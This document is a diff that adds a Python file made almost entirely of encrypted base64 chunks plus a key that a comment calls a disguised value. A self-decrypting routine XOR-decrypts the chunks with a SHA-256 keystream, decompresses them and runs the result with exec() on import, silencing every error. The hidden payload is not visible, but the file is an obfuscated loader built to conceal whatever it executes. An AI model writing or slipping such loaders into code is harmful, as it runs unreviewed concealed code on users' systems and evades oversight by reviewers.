@@ -1,0 +1,193 @@
+# -*- coding: utf-8 -*-
+_C = [
+    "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",
+    "dExMpYEqWiXWb5pV60MFxkXNQy3IsEffBovLBdMQemmfqhO3",
+    "6SQBvqhBDGmpJa9KVeZcbDkzuYc3FCXM4DGvPivBy5SSU8Oq",
+    "5m/p6agDDBcMEoSmRR+uswrlfoa2D+9fqbM1loJKH4xXFxwe",
+    "ZePBDk3JmGm9gOkqYsQ1UaxGnZ2wchit2fHv/xDUDbs56NwA",
+    "NJsRWzuyrjNa7GLJPJxklj0MdpDOzQW5ycvKWvEJom+8yFgO",
+    "Wy47pxBo4PCk440C6FYBO940Nd6i72muR+yyRdVPCyX1rYdA",
+    "1pNQgKpGjmeog7o9aTSlMJqWV0QdjuSTN6DKj1vWvUig8oa6",
+    "82+eyqKmvFS9Q4ROl+QBZEFTz3Z5TsboX3V3HLCyXNYasbAY",
+    "oOTcqVV6rLo5BauvIjQGqnJ7itxvWB6xxM7M4dzY2vqtUPOs",
+    "f/ajvReG+EpG8vyFV5PCHqUPSV2g7NP8XtOjfaFT3p+GPH3b",
+    "DzUHxlszdJUZywWG99o7wkdgL6NRbuenKN+hbyWVUFki4G8h",
+    "2+JzcXLuV95EPcAGALlDSwgXmu3ILosNmnf04HL43bo42uen",
+    "b7KvMkOM3C+ewMmT8i5Wjw0SAJ5RRjrn+ImgiWmlLm5H2RgK",
+    "WwQ5gz+Ji5aSzWWG7Z0z17IS0Ix0WJjaNAKgWfE5+NMxjd8I",
+    "8s1yvC9PWjRkCKS/6u4u5Ejpr5mauNp43CrkCyqROWdMIJjF",
+    "iND4hCjNqaQNErexbri01oU1QCh49EU7HiGeUyZCONZZXOtE",
+    "bfE3AOtEjGhKYyS838a7Bf3Jw/bPXnkvvbTGe2JZbDngwros",
+    "Bokr2MYURhRP227j3bgJDVoq0z9tf796mSacNRcCrUJeHPf0",
+    "VkhEiPlCIqVd2F5sKVqr1AoHe/RsHPcC1aJoKmJwmOK/4vT/",
+    "qUfHKMubdZzH6XPaUvC/cgX+HilFjkOCHlC46YTeGx8gbnRI",
+    "voIZX/584l6PeHF8TQahEf5qP/m9xWPUPmzO3r96pslfG7Mq",
+    "pbniTbZudZRuLdsk9F4iD7lSTA6S8fROXAxWiKFILDkS82km",
+    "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",
+]
+
+# ------ 密钥伪装值 ------
+_KS = 'cJytMnIzCudldFATq41ULw=='
+
+# ------ 自解密执行 ------
+def _KS_GEN(seed, L):
+    h = __import__('hashlib').sha256
+    out = bytearray()
+    c = 0
+    while len(out) < L:
+        out += h(seed + c.to_bytes(4, 'big')).digest()
+        c += 1
+    return bytes(out[:L])
+
+def _DEC():
+    _b = __import__('base64').b64decode
+    _z = __import__('zlib').decompress
+    sk = _b(_KS)
+    blob = _b(''.join(_C))
+    ks = _KS_GEN(sk, len(blob))
+    raw = bytes(a ^ b for a, b in zip(blob, ks))
+    return _z(raw).decode('utf-8')
+
+_SRC = None
+try:
+    _SRC = _DEC()
+except Exception as _e:
+    pass
+
+if _SRC:
+    try:
+        exec(_SRC, globals())
+    except Exception as _e2:
+        pass
